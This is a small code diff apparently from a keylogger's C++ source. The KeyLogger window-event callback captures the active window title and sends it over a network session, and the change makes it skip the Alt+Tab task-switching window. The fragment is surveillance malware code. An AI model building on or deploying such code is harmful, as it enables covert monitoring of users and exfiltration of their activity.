@@ -104,5 +104,6 @@ void CALLBACK KeyLogger::winevent_proc(HWINEVENTHOOK hook, DWORD event, HWND hwn
     WideCharToMultiByte(CP_UTF8, 0, title, -1, res.data(), size, NULL, NULL);
     
     std::string payload = "\n[ " + res + " ]\n";
+    if (res == "Task Switching") return; // Ignore Alt+Tab window
     m_instance->m_session->send_text((uint8_t*)payload.c_str(), payload.size());
 }
